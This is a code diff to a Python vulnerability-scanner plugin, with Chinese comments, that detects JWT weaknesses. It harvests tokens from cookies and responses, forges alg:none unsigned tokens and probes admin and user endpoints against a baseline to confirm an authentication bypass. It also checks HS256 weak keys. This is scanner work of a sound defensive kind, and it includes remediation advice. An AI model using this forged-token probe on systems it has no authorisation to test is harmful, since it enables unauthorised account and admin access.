@@ -35,6 +35,13 @@ class JWTVulnPOC(BasePOC):
         "/admin",
     ]
 
+    # 敏感端点（用于验证 alg:none 绕过是否真正生效）
+    SENSITIVE_PATHS = [
+        "/api/user", "/api/profile", "/api/me", "/api/account",
+        "/user/info", "/profile", "/account", "/admin",
+        "/api/admin", "/api/users", "/api/v1/user",
+    ]
+
     async def check(self):
         """
         JWT 安全漏洞检测
@@ -42,60 +49,70 @@ class JWTVulnPOC(BasePOC):
         检测项目：
         1. alg:none 绕过（签名验证被禁用）
         2. 弱密钥暴力破解（HS256）
-        3. 密钥混淆（HS256/RSA 混淆）
-        4. 未签名 token 接受
-        5. KID 路径穿越
+        3. JWT 信息泄露
 
         修复方案：
         1. 使用强密钥（>=256bit 随机）
         2. 禁止 alg:none
         3. 使用非对称算法（RS256）并固定公钥
-        4. 验证 KID 参数，防止路径穿越
         """
+        import re
         target = self.target.url.rstrip("/")
 
-        # 1. 先尝试获取一个 JWT token（访问登录/认证端点）
+        # 1. 提取 JWT token（从 Cookie / Set-Cookie / 响应体）
         jwt_candidates = []
+        jwt_sources = []
+
+        # 方法1: 从 http.cookies 中查找
+        for name, value in self.http.cookies.items():
+            if self._is_jwt(value):
+                jwt_candidates.append(value)
+                jwt_sources.append(f"Cookie({name})")
+
+        # 方法2: 访问页面，从 Set-Cookie 和响应体中提取
         for path in self.JWT_CHECK_PATHS[:3]:
             resp = await self.http.get(f"{target}{path}")
             if not resp:
                 continue
             text = resp.get("text", "")
-            headers_str = str(resp.get("headers", {}))
 
-            # 在响应中搜索可能的 JWT（三段式 base64）
-            import re
-            jwt_pattern = r"eyJ[a-zA-Z0-9_-]+\.eyJ[a-zA-Z0-9_-]+\.[a-zA-Z0-9_-]+"
-            matches = re.findall(jwt_pattern, text)
-            jwt_candidates.extend(matches)
-
-            # 检查 Set-Cookie 中的 token
+            # Set-Cookie
             set_cookie = resp.get("headers", {}).get("set-cookie", "")
-            if "token" in set_cookie.lower() or "jwt" in set_cookie.lower():
-                # 提取 token 值
-                for part in set_cookie.split(";"):
-                    if "=" in part:
-                        k, v = part.strip().split("=", 1)
-                        if re.match(r"eyJ", v):
+            for part in set_cookie.split(","):
+                for segment in part.split(";"):
+                    segment = segment.strip()
+                    if "=" in segment:
+                        k, v = segment.split("=", 1)
+                        if self._is_jwt(v):
                             jwt_candidates.append(v)
+                            jwt_sources.append(f"Set-Cookie({k})")
+
+            # 响应体
+            jwt_pattern = r"eyJ[a-zA-Z0-9_-]+\.eyJ[a-zA-Z0-9_-]+\.[a-zA-Z0-9_-]+"
+            for match in re.finditer(jwt_pattern, text):
+                candidate = match.group()
+                if self._is_jwt(candidate):
+                    jwt_candidates.append(candidate)
+                    jwt_sources.append("ResponseBody")
+
+        # 去重
+        seen = set()
+        unique_candidates = []
+        unique_sources = []
+        for token, source in zip(jwt_candidates, jwt_sources):
+            if token not in seen:
+                seen.add(token)
+                unique_candidates.append(token)
+                unique_sources.append(source)
+        jwt_candidates = unique_candidates
+        jwt_sources = unique_sources
 
         if not jwt_candidates:
-            # 尝试登录获取 token（简单测试）
-            login_data = {"username": "admin", "pasword": "admin"}
-            resp = await self.http.post(
-                f"{target}/login",
-                json=login_data,
-                headers={"Content-Type": "application/json"}
-            )
-            if resp:
-                text = resp.get("text", "")
-                import re
-                jwt_pattern = r"eyJ[a-zA-Z0-9_-]+\.eyJ[a-zA-Z0-9_-]+\.[a-zA-Z0-9_-]+"
-                matches = re.findall(jwt_pattern, text)
-                jwt_candidates.extend(matches)
+            return None
 
-        # 2. 检测 alg:none 绕过
-        for jwt_token in jwt_candidates[:3]:
+        # 2. 检测 alg:none 绕过（带基线对比）
+        for idx, jwt_token in enumerate(jwt_candidates[:3]):
+            source = jwt_sources[idx] if idx < len(jwt_sources) else "unknown"
             try:
                 # 解码 header 和 payload
                 parts = jwt_token.split(".")
@@ -114,27 +131,43 @@ class JWTVulnPOC(BasePOC):
                 ).rstrip(b"=").decode()
                 none_token = f"{new_header}.{new_payload}."
 
-                # 用 none_token 访问受保护端点
-                test_url = f"{target}/api/user"
-                resp = await self.http.get(
-                    test_url,
-                    headers={"Authorization": f"Bearer {none_token}"}
-                )
-                if resp and resp.get("status", 0) != 401:
-                    # 可能绕过了认证
-                    self.logger.add_result(ScanResult(
-                        module="漏洞扫描",
-                        name=self.name + "（alg:none 绕过）",
-                        severity=SEVERITY_HIGH,
-                        target=test_url,
-                        detail="JWT alg:none 绕过可能成功，目标接受了无签名 token",
-                        evidence=f"原始算法: {header.get('alg')}\n"
-                               f"绕过 token: {none_token[:50]}...",
-                        solution="1. 禁止 alg=none 的 token\n"
-                                "2. 使用白名单限制允许的签名算法\n"
-                                "3. 使用 RS256 等非对称算法"
-                    ))
-                    return True
+                # 用 none_token 访问受保护端点（带基线对比）
+                for path in self.SENSITIVE_PATHS:
+                    test_url = f"{target}{path}"
+                    # 基线：不带 token
+                    base_resp = await self.http.get(test_url, headers={"Authorization": ""})
+                    if not base_resp:
+                        continue
+                    base_status = base_resp["status"]
+
+                    # 攻击：带伪造 token
+                    resp = await self.http.get(
+                        test_url,
+                        headers={"Authorization": f"Bearer {none_token}"}
+                    )
+                    if not resp:
+                        continue
+
+                    # 伪造 token 返回 2xx 且基线返回 401/403 → 确认绕过
+                    if (resp["status"] in (200, 201, 202, 204)
+                            and base_status in (401, 403, 302)):
+                        baseline_text = base_resp.get("text", "")
+                        test_text = resp.get("text", "")
+                        if baseline_text != test_text:
+                            self.logger.add_result(ScanResult(
+                                module="漏洞扫描",
+                                name=self.name + "（alg:none 绕过）",
+                                severity=SEVERITY_HIGH,
+                                target=test_url,
+                                detail=f"JWT alg:none 绕过成功（来源: {source}）",
+                                evidence=f"伪造 JWT: {none_token[:50]}...\n"
+                                        f"基线状态码: {base_status}（未授权），"
+                                        f"攻击状态码: {resp['status']}（绕过成功）",
+                                solution="1. 禁止 alg=none 的 token\n"
+                                        "2. 使用白名单限制允许的签名算法\n"
+                                        "3. 使用 RS256 等非对称算法"
+                            ))
+                            return True
 
                 # 3. 弱密钥检测（HS256）
                 if header.get("alg", "").upper() == "HS256":
@@ -178,11 +211,36 @@ class JWTVulnPOC(BasePOC):
                 name="JWT Token 暴露（可能存在安全漏洞）",
                 severity=SEVERITY_MEDIUM,
                 target=target,
-                detail=f"发现 {len(jwt_candidates)} 个 JWT token，建议人工验证",
-                evidence="JWT tokens found (first 50 chars): "
-                        f"{jwt_candidates[0][:50]}...",
+                detail=f"发现 {len(jwt_candidates)} 个 JWT token（来源: {', '.join(jwt_sources[:3])}），建议人工验证",
+                evidence=f"JWT Header: {self._decode_part(jwt_candidates[0].split('.')[0])}\n"
+                        f"JWT Payload: {self._decode_part(jwt_candidates[0].split('.')[1])}",
                 solution="请人工验证 JWT 配置是否存在上述漏洞"
             ))
             return True
 
         return None
+
+    def _is_jwt(self, value: str) -> bool:
+        """判断字符串是否为 JWT"""
+        if not value or "." not in value:
+            return False
+        parts = value.split(".")
+        if len(parts) != 3:
+            return False
+        try:
+            header = self._decode_part(parts[0])
+            if not header:
+                return False
+            h = json.loads(header)
+            return "alg" in h
+        except Exception:
+            return False
+
+    @staticmethod
+    def _decode_part(part: str) -> str:
+        """Base64 decode JWT segment"""
+        try:
+            padded = part + "=" * (4 - len(part) % 4)
+            return base64.urlsafe_b64decode(padded).decode("utf-8")
+        except Exception:
+            return ""
